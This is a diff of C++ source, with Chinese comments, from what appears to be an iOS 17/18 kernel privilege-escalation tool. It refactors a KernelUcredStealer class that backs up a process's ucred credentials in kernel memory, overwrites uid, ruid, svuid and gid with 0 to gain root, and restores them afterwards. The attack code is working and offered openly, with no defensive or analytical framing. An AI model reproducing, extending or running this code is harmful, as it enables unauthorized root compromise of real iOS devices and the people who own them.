@@ -10,6 +10,49 @@
 
 namespace permissions {
 
+namespace {
+
+// ---- 第 43 轮：ucred 4 个 id 字段（cr_uid / cr_ruid / cr_svuid / cr_gid）的共享骨架 ----
+//   BackupUcred / RestoreUcred / PatchUID 三处原先各自写 4 行同名 getter/setter 调用，
+//   本轮收口成「字段表 + 读/写两个循环」：
+//     BackupUcredIdFields : 读 4 个字段到 io[0..3]（读成功才覆盖，失败保留传入原值），返回成功个数
+//     WriteUcredIdFields  : 写 4 个字段 in[0..3]（4 个 setter 全都会尝试写），全部成功才 true
+struct UcredIdField {
+    bool (kernel::KernelStructAccessor::*get)(uint64_t, uint32_t*) const;
+    bool (kernel::KernelStructAccessor::*set)(uint64_t, uint32_t) const;
+};
+
+const UcredIdField kUcredIdFields[4] = {
+    { &kernel::KernelStructAccessor::UcredUID,   &kernel::KernelStructAccessor::SetUcredUID   },
+    { &kernel::KernelStructAccessor::UcredRUID,  &kernel::KernelStructAccessor::SetUcredRUID  },
+    { &kernel::KernelStructAccessor::UcredSVUID, &kernel::KernelStructAccessor::SetUcredSVUID },
+    { &kernel::KernelStructAccessor::UcredGID,   &kernel::KernelStructAccessor::SetUcredGID   },
+};
+
+int BackupUcredIdFields(const kernel::KernelStructAccessor& acc, uint64_t ucred, uint32_t io[4]) {
+    if (ucred == 0) return 0;
+    int n = 0;
+    for (int i = 0; i < 4; i++) {
+        uint32_t v = 0;
+        if ((acc.*(kUcredIdFields[i].get))(ucred, &v)) {
+            io[i] = v;
+            n++;
+        }
+    }
+    return n;
+}
+
+bool WriteUcredIdFields(const kernel::KernelStructAccessor& acc, uint64_t ucred, const uint32_t in[4]) {
+    if (ucred == 0) return false;
+    bool ok = true;
+    for (int i = 0; i < 4; i++) {
+        ok = (acc.*(kUcredIdFields[i].set))(ucred, in[i]) && ok;
+    }
+    return ok;
+}
+
+} // namespace
+
 // iOS 17/18 行为分支（样本 libuiopsersvc: :2204 / :2186 / :2206）
 const char* KernelUcredStealer::PreferredPathForVersion(const char* ios_version) {
     kernel::versionsupport::IOSBehavior b =
@@ -188,13 +231,15 @@ void KernelUcredStealer::Steal(kernel::IKernelMemory* km,
 void KernelUcredStealer::BackupUcred(kernel::IKernelMemory* km, uint64_t ucred,
                                        kernel::IOffsetProvider* offsets) {
     // 第 21 轮：默认经 KernelStructAccessor（偏移 0 = 未解析 → 不读、保留 0 备份值）
+    // 第 43 轮：4 个 id 字段的读取收口到 kUcredIdFields 表 + BackupUcredIdFields
     if (use_accessor_) {
         kernel::KernelStructAccessor acc(km, offsets);
-        uint32_t v = 0;
-        if (acc.UcredUID(ucred, &v)) orig_uid_ = v;
-        if (acc.UcredRUID(ucred, &v)) orig_ruid_ = v;
-        if (acc.UcredSVUID(ucred, &v)) orig_svuid_ = v;
-        if (acc.UcredGID(ucred, &v)) orig_gid_ = v;
+        uint32_t ids[4] = {orig_uid_, orig_ruid_, orig_svuid_, orig_gid_};
+        BackupUcredIdFields(acc, ucred, ids);
+        orig_uid_ = ids[0];
+        orig_ruid_ = ids[1];
+        orig_svuid_ = ids[2];
+        orig_gid_ = ids[3];
         printf("[+] Backed up ucred (accessor): uid=%d ruid=%d svuid=%d gid=%d\n",
                orig_uid_, orig_ruid_, orig_svuid_, orig_gid_);
         return;
@@ -214,13 +259,11 @@ void KernelUcredStealer::BackupUcred(kernel::IKernelMemory* km, uint64_t ucred,
 void KernelUcredStealer::RestoreUcred(kernel::IKernelMemory* km, uint64_t ucred,
                                         kernel::IOffsetProvider* offsets) {
     // 第 21 轮：默认经 KernelStructAccessor
+    // 第 43 轮：4 个 id 字段写回收口到 kUcredIdFields 表 + WriteUcredIdFields
     if (use_accessor_) {
         kernel::KernelStructAccessor acc(km, offsets);
-        bool ok = true;
-        ok = acc.SetUcredUID(ucred, orig_uid_) && ok;      // 第 23 轮：统一走 setter
-        ok = acc.SetUcredRUID(ucred, orig_ruid_) && ok;
-        ok = acc.SetUcredSVUID(ucred, orig_svuid_) && ok;
-        ok = acc.SetUcredGID(ucred, orig_gid_) && ok;
+        const uint32_t ids[4] = {orig_uid_, orig_ruid_, orig_svuid_, orig_gid_};
+        bool ok = WriteUcredIdFields(acc, ucred, ids);
         printf(ok ? "[+] ucred restored (accessor)\n"
                   : "[-] ucred restore incomplete (accessor: offset unresolved)\n");
         return;
@@ -238,13 +281,11 @@ void KernelUcredStealer::PatchUID(kernel::IKernelMemory* km,
                                     uint64_t ucred,
                                     kernel::IOffsetProvider* offsets) {
     // 第 21 轮：默认经 KernelStructAccessor
+    // 第 43 轮：cr_uid / cr_ruid / cr_svuid / cr_gid 置 0 收口到 kUcredIdFields 表 + WriteUcredIdFields
     if (use_accessor_) {
         kernel::KernelStructAccessor acc(km, offsets);
-        bool ok = true;
-        ok = acc.SetUcredUID(ucred, 0) && ok;   // cr_uid = 0
-        ok = acc.SetUcredRUID(ucred, 0) && ok;  // 第 23 轮：cr_ruid = 0（原为 acc.WriteU32 + 外取 UcredRUID）
-        ok = acc.SetUcredSVUID(ucred, 0) && ok; // 第 23 轮：cr_svuid = 0（原为 acc.WriteU32 + 外取 UcredSVUID）
-        ok = acc.SetUcredGID(ucred, 0) && ok;   // cr_gid = 0
+        const uint32_t zeros[4] = {0, 0, 0, 0};
+        bool ok = WriteUcredIdFields(acc, ucred, zeros);
         printf(ok ? "[+] UID/GID patched to 0 (accessor)\n"
                   : "[-] UID/GID patch incomplete (accessor: offset unresolved)\n");
         return;
